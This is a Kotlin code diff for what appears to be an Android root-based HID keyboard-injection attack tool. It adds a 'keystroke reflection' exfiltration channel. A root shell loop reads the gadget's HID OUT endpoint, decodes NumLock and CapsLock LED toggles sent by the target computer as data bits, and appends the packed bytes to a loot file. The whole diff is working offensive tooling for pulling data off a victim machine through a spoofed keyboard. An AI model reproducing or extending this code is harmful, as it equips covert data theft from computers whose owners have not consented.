@@ -133,6 +133,11 @@ class GadgetManager(
   @Volatile private var hostLockBits: Int? = null
   @Volatile private var hostLockReplySeen = false
   @Volatile private var hostLockReadAtMs = 0L
+  private val exfilFileLock = Any()
+  private val exfilReflectionLock = Any()
+  @Volatile private var exfilReflectionProcess: Process? = null
+  @Volatile private var exfilReflectionThread: Thread? = null
+  @Volatile private var exfilReflectionPacker: ReflectionBitPacker? = null
   @Volatile private var savedHostLockBits: Int? = null
 
   class HidWriteException(
@@ -910,6 +915,7 @@ class GadgetManager(
     )
     statusRef.set(next)
     emit(next)
+    setExfilReflectionEnabled(false)
     releaseHeldInputBestEffort()
     val spoofedIdentity = attackModeIdentity
     if (attackModeStorage) {
@@ -1280,6 +1286,9 @@ class GadgetManager(
       if (!force && hostLockBits != null && lockedNow - hostLockReadAtMs < 100) return hostLockBits
       hostLockReadAtMs = lockedNow
       if (!prefs.armed || !statusRef.get().gadgetBound) return hostLockBits
+      // While reflection is active its reader owns the HID OUT endpoint;
+      // reading here would consume reflected data bits.
+      if (exfilReflectionProcess != null) return hostLockBits
       val path = prefs.activeKeyboardDev ?: return hostLockBits
       val script = "timeout 0.3 dd if=${shQuote(path)} bs=1 count=1 2>/dev/null | od -An -tu1"
       val result = root.exec(script, timeoutSec = 2)
@@ -1304,15 +1313,128 @@ class GadgetManager(
   fun appendExfil(value: Int) {
     val file = File(context.filesDir, "loot.bin")
     try {
-      file.appendBytes(
-        byteArrayOf(
-          (value and 0xFF).toByte(),
-          ((value ushr 8) and 0xFF).toByte(),
-        ),
-      )
+      synchronized(exfilFileLock) {
+        file.appendBytes(
+          byteArrayOf(
+            (value and 0xFF).toByte(),
+            ((value ushr 8) and 0xFF).toByte(),
+          ),
+        )
+      }
       log.log("exfil", "Appended $value to ${file.absolutePath}")
     } catch (e: Exception) {
       log.logError("exfil", "Could not append to loot.bin: ${e.message}")
+    }
+  }
+
+  /**
+   * Enable or disable keystroke reflection. While enabled, a root reader owns
+   * the keyboard HID OUT endpoint: NumLock changes are stored as 1 bits,
+   * CapsLock changes as 0 bits, packed MSB-first into loot.bin to match the
+   * reference encoders. ScrollLock terminates the transmission and is not data.
+   */
+  internal fun setExfilReflectionEnabled(enabled: Boolean) {
+    synchronized(exfilReflectionLock) {
+      if (enabled) startExfilReflectionLocked() else stopExfilReflectionLocked()
+    }
+  }
+
+  private fun startExfilReflectionLocked() {
+    if (exfilReflectionProcess != null) return
+    if (!prefs.armed) {
+      log.logError("exfil", "Keystroke reflection requires an armed session")
+      return
+    }
+    val path = prefs.activeKeyboardDev
+    if (path == null || !path.matches(Regex("/dev/hidg[0-9]+"))) {
+      log.logError("exfil", "No HID OUT device is available for keystroke reflection")
+      return
+    }
+    val baseline = scriptLockBits(force = true)
+    val packer = ReflectionBitPacker(::appendReflectionByte)
+    val script = """
+      S=/data/local/tmp/tapducky-reflection.stop
+      rm -f ${'$'}S
+      while [ ! -f ${'$'}S ]; do
+        timeout 0.2 dd if='$path' bs=1 count=1 2>/dev/null
+      done
+      rm -f ${'$'}S
+    """.trimIndent()
+    val process = try {
+      ProcessBuilder("su", "-c", script).redirectErrorStream(true).start()
+    } catch (t: Throwable) {
+      log.logError("exfil", "Could not start keystroke reflection: ${t.message}")
+      return
+    }
+    exfilReflectionProcess = process
+    exfilReflectionPacker = packer
+    var previous = baseline
+    val thread = Thread {
+      try {
+        val input = process.inputStream
+        val buffer = ByteArray(32)
+        while (true) {
+          val n = input.read(buffer)
+          if (n < 0) break
+          for (i in 0 until n) {
+            val current = buffer[i].toInt() and 0x07
+            synchronized(lockReadLock) {
+              hostLockBits = current
+              hostLockReadAtMs = System.currentTimeMillis()
+              hostLockReplySeen = true
+            }
+            val prev = previous
+            previous = current
+            if (prev == null) continue
+            val changed = prev xor current
+            if (changed and 0x01 != 0) packer.addBit(1) // NumLock = 1
+            if (changed and 0x02 != 0) packer.addBit(0) // CapsLock = 0
+          }
+        }
+      } catch (_: Throwable) {
+      } finally {
+        val pending = packer.pendingBits()
+        if (pending > 0) {
+          log.log("exfil", "Reflection ended with $pending pending bits dropped")
+        }
+      }
+    }.apply {
+      isDaemon = true
+      name = "exfil-reflection"
+      start()
+    }
+    exfilReflectionThread = thread
+    log.log("exfil", "Keystroke reflection enabled on $path")
+  }
+
+  private fun stopExfilReflectionLocked() {
+    val process = exfilReflectionProcess ?: return
+    val thread = exfilReflectionThread
+    exfilReflectionProcess = null
+    exfilReflectionThread = null
+    exfilReflectionPacker = null
+    try {
+      root.exec("touch /data/local/tmp/tapducky-reflection.stop", timeoutSec = 3, logOutput = false)
+    } catch (_: Throwable) {
+    }
+    try {
+      process.destroy()
+    } catch (_: Throwable) {
+    }
+    try {
+      thread?.join(500)
+    } catch (_: Throwable) {
+    }
+    log.log("exfil", "Keystroke reflection disabled")
+  }
+
+  private fun appendReflectionByte(byte: Byte) {
+    val file = File(context.filesDir, "loot.bin")
+    try {
+      synchronized(exfilFileLock) { file.appendBytes(byteArrayOf(byte)) }
+      log.log("exfil", "Reflected byte 0x${Integer.toHexString(byte.toInt() and 0xFF)}")
+    } catch (e: Exception) {
+      log.logError("exfil", "Could not append a reflected byte: ${e.message}")
     }
   }
 
@@ -1651,6 +1773,7 @@ class GadgetManager(
       throw e
     } finally {
       setScriptJitter(null, null)
+      setExfilReflectionEnabled(false)
       if (reserved) synchronized(executionLock) {
         activeKeyboardMarker?.delete()
         activeKeyboardMarker = null
